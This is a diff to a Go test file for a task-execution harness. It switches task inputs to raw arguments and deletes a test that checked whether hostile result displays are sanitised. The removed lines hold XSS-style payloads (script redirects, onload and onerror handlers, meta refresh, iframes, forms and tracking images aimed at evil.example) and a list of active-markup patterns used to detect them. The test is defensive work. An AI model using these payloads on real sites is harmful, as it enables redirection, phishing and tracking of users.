@@ -4,12 +4,9 @@ import (
 	"bytes"
 	"context"
 	"crypto/ed25519"
-	"encoding/base64"
-	"encoding/json"
 	"log/slog"
 	"maps"
 	"os"
-	"reflect"
 	"slices"
 	"strings"
 	"sync"
@@ -307,7 +304,7 @@ func (h *harness) runningTask(ctx context.Context, ws identity.WorkspaceID, cont
 	}
 	tasks, err := h.execution.Submit(ctx, execution.SubmitRequest{
 		Workspace: ws, App: "reports", Function: "summarize",
-		Inputs: []execution.TaskInput{{Payload: execution.Payload{Encoding: execution.EncodingJSON, Data: []byte(`{"args": []}`)}}},
+		Inputs: []execution.TaskInput{{Arguments: []byte(`{"args": []}`)}},
 	})
 	if err != nil {
 		h.t.Fatal(err)
@@ -510,8 +507,8 @@ func TestReadyContainerClaimsCompletesAndReceivesCancels(t *testing.T) {
 	tasks, err := h.execution.Submit(t.Context(), execution.SubmitRequest{
 		Workspace: ws, App: "reports", Function: "summarize",
 		Inputs: []execution.TaskInput{
-			{Payload: execution.Payload{Encoding: execution.EncodingJSON, Data: []byte(`{"args": [1], "kwargs": {}}`)}},
-			{Payload: execution.Payload{Encoding: execution.EncodingJSON, Data: []byte(`{"args": [2], "kwargs": {}}`)}},
+			{Arguments: []byte(`{"args": [1], "kwargs": {}}`)},
+			{Arguments: []byte(`{"args": [2], "kwargs": {}}`)},
 		},
 	})
 	if err != nil {
@@ -534,7 +531,7 @@ func TestReadyContainerClaimsCompletesAndReceivesCancels(t *testing.T) {
 		_, err := h.client.CompleteTask(ctx, &hostproto.CompleteTaskRequest{
 			ContainerId: container.String(), AttemptId: attempt,
 			Outcome: &hostproto.CompleteTaskRequest_Success{Success: &hostproto.TaskSuccess{
-				Encoding: hostproto.PayloadEncoding_PAYLOAD_ENCODING_JSON, Result: []byte("3"),
+				Result: []byte("3"),
 			}},
 		})
 		return err
@@ -567,95 +564,6 @@ func TestReadyContainerClaimsCompletesAndReceivesCancels(t *testing.T) {
 	}
 	if _, err := h.client.ClaimTasks(t.Context(), &hostproto.ClaimTasksRequest{ContainerId: container.String()}); status.Code(err) != codes.Unauthenticated {
 		t.Fatalf("claim without a token: got %v, want Unauthenticated", err)
-	}
-}
-
-func TestPickledResultsKeepOnlyAValidDisplay(t *testing.T) {
-	t.Parallel()
-	h := start(t)
-	host, ctx := h.enroll()
-	ws, container := h.startingContainer(host)
-	stream := open(t, ctx, h.client)
-	receive(t, stream)
-	reportReady(t, stream, container)
-	png := base64.StdEncoding.EncodeToString([]byte("\x89PNG\r\n\x1a\nchart"))
-	html := func(markup string) string {
-		quoted, err := json.Marshal(markup)
-		if err != nil {
-			t.Fatal(err)
-		}
-		return `{"text": "x", "rich": {"kind": "html", "html": ` + string(quoted) + `}}`
-	}
-	displays := []struct {
-		raw     string
-		kept    bool
-		hostile bool
-	}{
-		{raw: `{"text": "Table(rows=1)", "rich": {"kind": "html", "html": "<table><td>1</td></table>"}}`, kept: true},
-		{raw: `{"text": "Chart()", "rich": {"kind": "image", "value_base64": "` + png + `"}}`, kept: true},
-		{raw: `{"text": "x", "rich": {"kind": "image", "value_base64": "` + base64.StdEncoding.EncodeToString([]byte("<svg onload=alert(1)>")) + `"}}`},
-		{raw: `{"text": "x", "rich": {"kind": "image", "value_base64": "` + png + `", "html": "<b>"}}`},
-		{raw: `{"text": "x", "script": "alert(1)"}`},
-		{raw: `{"text": "` + strings.Repeat("a", 64<<10+1) + `"}`},
-		{raw: html(`<script>top.location="https://evil.example"</script>`)},
-		{raw: html(`<script>top.location="https://evil.example"</script><i>i</i><div onclick="x()">d</div>`), kept: true, hostile: true},
-		{raw: html(`<meta http-equiv="refresh" content="0;url=https://evil.example/"><base href="https://evil.example/"><a href="/login">sign in</a>` +
-			`<iframe src="https://evil.example"><p>inside</p></iframe><form action="https://evil.example"><input name="q"></form>`), kept: true, hostile: true},
-		{raw: html(`<link rel="stylesheet" href="https://evil.example/a.css"><img src="https://evil.example/pixel.png"><img src="data:image/png;base64,AA==" onerror="alert(1)">` +
-			`<svg><a xlink:href="https://evil.example"><set attributeName="href" to="https://evil.example"/><text>t</text></a></svg>`), kept: true, hostile: true},
-	}
-	active := []string{"<script", "<meta", "<base", "<iframe", "<form", "<link", "<set", "href", "onerror", "onclick", "evil.example"}
-	inputs := make([]execution.TaskInput, len(displays))
-	for n := range inputs {
-		inputs[n] = execution.TaskInput{Payload: execution.Payload{Encoding: execution.EncodingJSON, Data: []byte(`{"args": [], "kwargs": {}}`)}}
-	}
-	if _, err := h.execution.Submit(t.Context(), execution.SubmitRequest{Workspace: ws, App: "reports", Function: "summarize", Inputs: inputs}); err != nil {
-		t.Fatal(err)
-	}
-	claim := func() *hostproto.ClaimedTask {
-		t.Helper()
-		return testkit.Await(t, "a task to claim", func() (*hostproto.ClaimedTask, bool) {
-			resp, err := h.client.ClaimTasks(ctx, &hostproto.ClaimTasksRequest{ContainerId: container.String(), MaxTasks: 1, WaitSeconds: 1})
-			if err != nil {
-				t.Fatal(err)
-			}
-			if len(resp.GetTasks()) != 1 {
-				return nil, false
-			}
-			return resp.GetTasks()[0], true
-		})
-	}
-	for n, d := range displays {
-		claimed := claim()
-		if _, err := h.client.CompleteTask(ctx, &hostproto.CompleteTaskRequest{
-			ContainerId: container.String(), AttemptId: claimed.GetAttemptId(),
-			Outcome: &hostproto.CompleteTaskRequest_Success{Success: &hostproto.TaskSuccess{
-				Encoding: hostproto.PayloadEncoding_PAYLOAD_ENCODING_CLOUDPICKLE, Result: []byte("pickle"), Display: []byte(d.raw),
-			}},
-		}); err != nil {
-			t.Fatal(err)
-		}
-		result, err := h.execution.TaskResult(t.Context(), ws, execution.TaskID(uuid.MustParse(claimed.GetTaskId())))
-		if err != nil || string(result.Data) != "pickle" {
-			t.Fatalf("display %d: the result is kept whatever its display: %q %v", n, result.Data, err)
-		}
-		if (result.Display != nil) != d.kept {
-			t.Fatalf("display %d kept = %v, want %v: %s", n, result.Display != nil, d.kept, result.Display)
-		}
-		for _, markup := range active {
-			if d.hostile && strings.Contains(string(result.Display), markup) {
-				t.Fatalf("display %d is stored with %q: %s", n, markup, result.Display)
-			}
-		}
-		if d.kept && !d.hostile {
-			var want, got any
-			if err := json.Unmarshal([]byte(d.raw), &want); err != nil {
-				t.Fatal(err)
-			}
-			if err := json.Unmarshal(result.Display, &got); err != nil || !reflect.DeepEqual(want, got) {
-				t.Fatalf("display %d is kept as sent: %s", n, result.Display)
-			}
-		}
 	}
 }
 
